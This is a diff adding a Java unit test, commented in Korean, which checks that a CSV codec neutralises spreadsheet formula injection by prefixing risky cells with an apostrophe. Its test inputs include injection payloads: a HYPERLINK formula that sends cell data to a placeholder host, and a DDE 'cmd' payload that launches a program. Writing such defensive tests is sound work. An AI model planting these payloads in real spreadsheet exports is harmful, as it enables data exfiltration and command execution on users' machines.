@@ -101,6 +101,25 @@ class CsvCodecTest {
     }
 
     @Test
+    @DisplayName("S3-014 — 표계산용 셀은 = + - @ 탭 CR 로 시작하는 문자열 앞에 ' 를 붙이고, 숫자·평문은 그대로 둔다")
+    void spreadsheetCellNeutralizesFormulas() {
+        assertEquals("\"'=HYPERLINK(\"\"http://x/?d=\"\"&A2,\"\"상세\"\")\"",
+                CsvCodec.spreadsheetCell("=HYPERLINK(\"http://x/?d=\"&A2,\"상세\")"), "수식 + RFC 4180 인용");
+        assertEquals("'=cmd|' /C calc'!A0", CsvCodec.spreadsheetCell("=cmd|' /C calc'!A0"));
+        assertEquals("'+1", CsvCodec.spreadsheetCell("+1"));
+        assertEquals("'-x", CsvCodec.spreadsheetCell("-x"));
+        assertEquals("'@SUM(A1)", CsvCodec.spreadsheetCell("@SUM(A1)"));
+        assertEquals("'\tx", CsvCodec.spreadsheetCell("\tx"));
+        assertEquals("\"'\rx\"", CsvCodec.spreadsheetCell("\rx"), "CR 은 중화 뒤 인용");
+        assertEquals("-1", CsvCodec.spreadsheetCell(-1L), "숫자 값은 음수여도 그대로");
+        assertEquals("server01", CsvCodec.spreadsheetCell("server01"));
+        assertEquals("a=b", CsvCodec.spreadsheetCell("a=b"), "첫 글자만 본다");
+        assertEquals("", CsvCodec.spreadsheetCell(null));
+        assertEquals("", CsvCodec.spreadsheetCell(""));
+        assertEquals("=x", CsvCodec.cell("=x"), "cell 은 기계용(RAG 학습 CSV 왕복) — 중화하지 않는다");
+    }
+
+    @Test
     @DisplayName("파싱 → 재작성 왕복")
     void roundTrip() {
         // ⚠ 인용이 꼭 필요한 셀만 인용된 입력이어야 왕복이 성립한다(QUOTE_MINIMAL).
